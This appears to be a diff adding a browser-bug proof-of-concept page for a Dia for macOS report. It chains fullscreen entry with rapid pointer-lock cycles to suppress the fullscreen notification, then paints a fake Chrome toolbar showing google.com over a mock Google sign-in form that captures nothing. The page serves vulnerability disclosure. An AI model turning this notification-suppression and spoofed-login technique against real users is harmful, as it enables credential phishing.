@@ -1,0 +1,241 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Dia — fullscreen notification suppression PoC</title>
+<style>
+  :root { color-scheme: dark; }
+  html,body { margin:0; height:100%; background:#07070b; color:#e9e9f2;
+              font:15px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; }
+
+  /* ---- trigger page: a title and a button, nothing else ------------------ */
+  #intro { height:100%; display:flex; flex-direction:column; align-items:center;
+           justify-content:center; gap:30px; padding:24px; box-sizing:border-box; }
+  #intro h1 { font-size:27px; font-weight:600; margin:0; text-align:center; letter-spacing:-.2px; }
+  #go { padding:20px 54px; font:600 18px/1.2 inherit; cursor:pointer; color:#07070b;
+        background:#e9e9f2; border:0; border-radius:10px; }
+  #go:hover { background:#fff; }
+  :fullscreen #intro { display:none; }
+
+  /* ---- fake browser chrome + inert sign-in mock -------------------------- */
+  /* Everything below is drawn by the PAGE. It exists to show what the suppressed fullscreen
+     notification enables. No field is ever read, stored or transmitted. Hidden until fullscreen
+     actually engages — the swap is the demonstration. */
+  #spoof { display:none; position:fixed; inset:0; z-index:10; background:#fff; color:#202124;
+           font:14px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; }
+
+  .chrome { background:#dee1e6; border-bottom:1px solid #b6b9bd; user-select:none; }
+  .tabsrow { display:flex; align-items:flex-end; height:40px; padding:6px 10px 0; gap:8px; }
+  .lights { display:flex; gap:8px; align-items:center; padding:0 8px 8px 2px; }
+  .lights i { width:12px; height:12px; border-radius:50%; display:block; }
+  .tab { background:#fff; border-radius:9px 9px 0 0; padding:8px 16px; font-size:13px;
+         display:flex; align-items:center; gap:8px; min-width:190px; box-shadow:0 -1px 0 #b6b9bd; }
+  .tab .fav { width:14px; height:14px; border-radius:50%;
+              background:conic-gradient(#ea4335 0 25%,#fbbc05 0 50%,#34a853 0 75%,#4285f4 0); }
+  .toolbar { display:flex; align-items:center; gap:12px; padding:8px 14px; background:#fff;
+             border-bottom:1px solid #dadce0; }
+  .nav { color:#5f6368; font-size:17px; letter-spacing:2px; }
+  .omni { flex:1; display:flex; align-items:center; gap:9px; background:#f1f3f4;
+          border-radius:18px; padding:8px 15px; font-size:14px; color:#202124; }
+  .omni .lock { color:#5f6368; font-size:12px; }
+  .omni .host { font-weight:500; }
+  .omni .rest { color:#5f6368; }
+
+  .signin { max-width:450px; margin:8vh auto 0; border:1px solid #dadce0; border-radius:8px;
+            padding:44px 40px 34px; text-align:center; }
+  .wordmark { font-size:26px; letter-spacing:-.5px; margin-bottom:14px; }
+  .wordmark b:nth-child(1){color:#4285f4} .wordmark b:nth-child(2){color:#ea4335}
+  .wordmark b:nth-child(3){color:#fbbc05} .wordmark b:nth-child(4){color:#4285f4}
+  .wordmark b:nth-child(5){color:#34a853} .wordmark b:nth-child(6){color:#ea4335}
+  .signin h2 { font-weight:400; font-size:23px; margin:0 0 8px; }
+  .signin p  { color:#5f6368; margin:0 0 26px; font-size:15px; }
+  .signin input { width:100%; box-sizing:border-box; padding:13px 15px; font-size:15px;
+                  border:1px solid #dadce0; border-radius:4px; margin-bottom:16px; }
+  .signin .row { display:flex; justify-content:space-between; align-items:center; margin-top:8px; }
+  .signin a { color:#1a73e8; text-decoration:none; font-weight:500; font-size:14px; }
+  .signin button { background:#1a73e8; color:#fff; border:0; border-radius:4px;
+                   padding:10px 24px; font-size:14px; font-weight:500; cursor:not-allowed; }
+
+  /* Evidence + provenance, deliberately small so the demonstration still reads. */
+  #evid { position:fixed; right:10px; bottom:34px; font:12px/1.4 ui-monospace,Menlo,monospace;
+          color:#3c4043; background:#ffffffcc; border:1px solid #dadce0; border-radius:6px;
+          padding:6px 9px; white-space:pre; }
+  #badge { position:fixed; left:0; right:0; bottom:0; text-align:center; padding:5px;
+           background:#b00020; color:#fff; font:600 12px/1.3 -apple-system,sans-serif;
+           letter-spacing:.3px; }
+</style>
+
+<div id="intro">
+  <h1>Dia for macOS — fullscreen notification suppression</h1>
+  <button id="go">Start</button>
+</div>
+
+<div id="spoof">
+  <div class="chrome">
+    <div class="tabsrow">
+      <div class="lights"><i style="background:#ff5f57"></i><i style="background:#febc2e"></i><i style="background:#28c840"></i></div>
+      <div class="tab"><span class="fav"></span><span>Sign in – Google Accounts</span></div>
+    </div>
+    <div class="toolbar">
+      <span class="nav">&#8592; &#8594; &#8635;</span>
+      <div class="omni">
+        <span class="lock">&#128274;</span>
+        <span><span class="host">google.com</span><span class="rest">/accounts/signin</span></span>
+      </div>
+      <span class="nav">&#9734; &#8942;</span>
+    </div>
+  </div>
+
+  <div class="signin">
+    <div class="wordmark"><b>G</b><b>o</b><b>o</b><b>g</b><b>l</b><b>e</b></div>
+    <h2>Sign in</h2>
+    <p>to continue to Gmail</p>
+    <!-- Inert by construction: no name attributes, no submit handler, no listeners, no storage,
+         no network. Nothing typed here is read by any script on this page. -->
+    <form onsubmit="return false" autocomplete="off">
+      <input type="email" placeholder="Email or phone" autocomplete="off">
+      <input type="password" placeholder="Password" autocomplete="off">
+      <div class="row"><a href="#" onclick="return false">Forgot password?</a>
+        <button type="button" disabled>Next</button></div>
+    </form>
+  </div>
+
+  <div id="evid"></div>
+  <div id="badge">PROOF OF CONCEPT — local security test for a Dia browser bug report — this toolbar and form are drawn by the web page and capture nothing</div>
+</div>
+
+<script>
+
+const Q          = new URLSearchParams(location.search);
+const LOCK_DELAY = +(Q.get('lock')     ?? 50);  // ms after entering fullscreen before locking
+const CYCLES     = +(Q.get('cycles')   ?? 1);    // lock/release cycles
+const DEADLINE   = +(Q.get('deadline') ?? 2000); // keep retrying a refused lock until this
+const PRELOCK    = Q.get('prelock') === '1';     // OFF by default — see above
+const HOLD_MS    = +(Q.get('hold')     ?? 0);    // 0 = release immediately
+const LIMIT_MS   = +(Q.get('limit')    ?? 0);    // 0 = no auto-exit; Escape is the only way out
+
+const spoofEl = document.getElementById('spoof');
+const evid    = document.getElementById('evid');
+
+let t0 = 0, running = false, killer = 0, raf = 0;
+let kills = 0, killDeadline = 0, pumping = false;
+const events = [];
+const now = () => performance.now() - t0;
+
+// The transcript is the timing evidence. It is not rendered on the trigger page — it goes to the
+// console, and on exit to the local collector in serve.py.
+function log(m) {
+  const line = `[${now().toFixed(1).padStart(8)} ms] ${m}`;
+  events.push(line);
+  console.log(line);
+}
+
+function tick() {
+  const fs = !!document.fullscreenElement;
+  const pl = !!document.pointerLockElement;
+  evid.textContent = `t=${(now()/1000).toFixed(2)}s  fullscreen=${fs ? 'YES' : 'no'}  pointerLock=${pl ? 'yes' : 'no'}`;
+  document.title = `FS=${fs?1:0} PL=${pl?1:0}`;
+  raf = requestAnimationFrame(tick);
+}
+
+function finish(why) {
+  clearTimeout(killer);
+  log(`--- finishing (${why}) ---`);
+  try { document.exitPointerLock && document.exitPointerLock(); } catch (e) {}
+  try { if (document.fullscreenElement) document.exitFullscreen(); } catch (e) {}
+  running = false;
+  sendTranscript();
+}
+
+let sent = false;
+function sendTranscript() {
+  if (sent || !events.length) return;
+  sent = true;
+  setTimeout(() => {
+    try {
+      navigator.sendBeacon('/report', new Blob(
+        [JSON.stringify({ test: 'PoC', origin: location.origin, events })],
+        { type: 'application/json' }));
+    } catch (e) {}
+  }, 150);
+}
+
+// Ask for pointer lock as early as it will be accepted, retrying on refusal rather than waiting a
+// tuned interval. Each completed lock/release pair clears the shared notification slot; a few
+// cycles cover a notification presented slightly after fullscreen entry.
+function pump() {
+  if (pumping) return;
+  pumping = true;
+  requestAnimationFrame(() => {
+    pumping = false;
+    if (!document.fullscreenElement) return;
+    if (kills >= CYCLES || performance.now() > killDeadline) return;
+    if (document.pointerLockElement) return;   // release is driven by pointerlockchange
+    const p = document.documentElement.requestPointerLock();
+    if (p && p.catch) p.catch(() => pump());
+  });
+}
+
+document.addEventListener('fullscreenchange', () => {
+  const on = !!document.fullscreenElement;
+  log(`fullscreenchange -> ${on ? 'ENTERED' : 'exited'}`);
+
+  // The swap. A real navigation would drop fullscreen, so the fake chrome is painted as a
+  // full-viewport layer inside the same fullscreen document.
+  spoofEl.style.display = on ? 'block' : 'none';
+  if (!on) {
+    cancelAnimationFrame(raf);
+    running = false;
+    sendTranscript();          // Escape is the normal way out, so the log must be flushed here
+    return;
+  }
+  log('swapped the whole viewport to the fake browser chrome + sign-in page');
+
+  killDeadline = performance.now() + LOCK_DELAY + DEADLINE;
+  setTimeout(pump, LOCK_DELAY);
+});
+
+document.addEventListener('pointerlockchange', () => {
+  const locked = !!document.pointerLockElement;
+  log(`pointerlockchange -> ${locked ? 'LOCKED' : 'unlocked'}`);
+  if (!locked) {
+    kills++;
+    log(`   ^ this is the event that destroys the shared toast slot (cycle ${kills})`);
+    pump();
+    return;
+  }
+  if (HOLD_MS <= 0) { log('exitPointerLock() immediately'); document.exitPointerLock(); }
+  else setTimeout(() => { log(`exitPointerLock() after ${HOLD_MS} ms`);
+                          document.exitPointerLock(); }, HOLD_MS);
+});
+
+document.addEventListener('pointerlockerror', () => {
+  log('pointerlockerror — refused (transition still animating); retrying next frame');
+  pump();
+});
+
+function start() {
+  if (running || document.fullscreenElement) return;
+  running = true;
+  t0 = performance.now();
+  events.length = 0;
+  kills = 0;
+  sent = false;
+  log('user gesture');
+  if (LIMIT_MS > 0) killer = setTimeout(() => finish('safety auto-exit'), LIMIT_MS);
+  else log('auto-exit disabled — fullscreen persists until Escape');
+  raf = requestAnimationFrame(tick);
+  if (PRELOCK) {
+    // Taking the lock before the transition starts avoids the refusal window entirely.
+    log('requestPointerLock() before fullscreen (prelock)');
+    const q = document.documentElement.requestPointerLock();
+    if (q && q.catch) q.catch(e => log('  prelock rejected: ' + e.name));
+  }
+  log('requestFullscreen() ...');
+  const p = document.documentElement.requestFullscreen();
+  if (p && p.catch) p.catch(e => log('requestFullscreen rejected: ' + e.name));
+}
+
+document.getElementById('go').addEventListener('click', start);
+// Escape is only observed, never swallowed — it must keep exiting fullscreen.
+document.addEventListener('keydown', e => { if (e.key === 'Escape') log('Escape'); });
+tick();
+</script>
